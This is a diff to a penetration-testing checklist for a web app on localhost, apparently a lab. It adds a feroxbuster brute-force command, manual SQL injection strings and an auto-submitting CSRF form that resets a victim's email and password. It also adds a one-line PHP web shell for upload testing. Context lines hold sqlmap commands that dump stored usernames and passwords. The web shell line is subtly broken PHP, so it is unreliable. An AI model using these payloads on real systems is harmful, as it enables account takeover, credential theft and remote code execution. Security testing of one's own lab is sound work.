@@ -17,6 +17,9 @@ ffuf -u https://localhost:8880/FUZZ -w /usr/share/seclists/Discovery/Web-Content
 gobuster dir -u https://127.0.0.1:8880/ -w /usr/share/seclists/Discovery/Web-Content/common.txt -k
 ```
 - feroxbuster CLI tool
+```
+feroxbuster -u https://localhost:8880/ -w /usr/share/seclists/Discovery/Web-Content/common.txt --insecure
+```
 ### **Phase 2: Server & Security Configuration Testing**
 | S.no | Vulnerability                                    |
 | ---- | ------------------------------------------------ |
@@ -59,6 +62,13 @@ sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite --tables --batch
 sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users --columns --batch
 sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users -C username,password --dump --batch
 ```
+- SQL manual
+```
+' OR 1 = 1 --
+' OR 1 = 2 --
+' ORDER BY 5 --
+' UNION SELECT NULL,NULL,NULL,NULL,NULL --
+```
 ### **Phase 5: Session Management Testing**
 | S.no | Vulnerability                              |
 | ---- | ------------------------------------------ |
@@ -80,8 +90,27 @@ sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users -C username,pas
 | 33   | IDOR                 |
 | 34   | CSRF Attack          |
 | 35   | Weak password policy |
+- CSRF payload
+```
+<form action="https://localhost:8880/dashboard/update-profile" method="POST">
+  <input type="hidden" name="full&#95;name" value="Attacker" />
+  <input type="hidden" name="email" value="attacker@gmail.com" />
+  <input type="hidden" name="phone" value="" />
+  <input type="hidden" name="address" value="" />
+  <input type="hidden" name="new&#95;password" value="attacker" />
+  <input type="submit" value="Submit request" />
+</form>
+<script>
+  history.pushState('', '', '/');
+  document.forms[0].submit();
+</script>
+```
 ### **Phase 8: Advanced Vulnerability Testing**
 | S.no | Vulnerability             |
 | ---- | ------------------------- |
 | 36   | SSRF Attack               |
 | 37   | File Upload Vulnerability |
+- File upload (PHP)
+```
+<?php execute($_GET('cmd')); ?>
+```
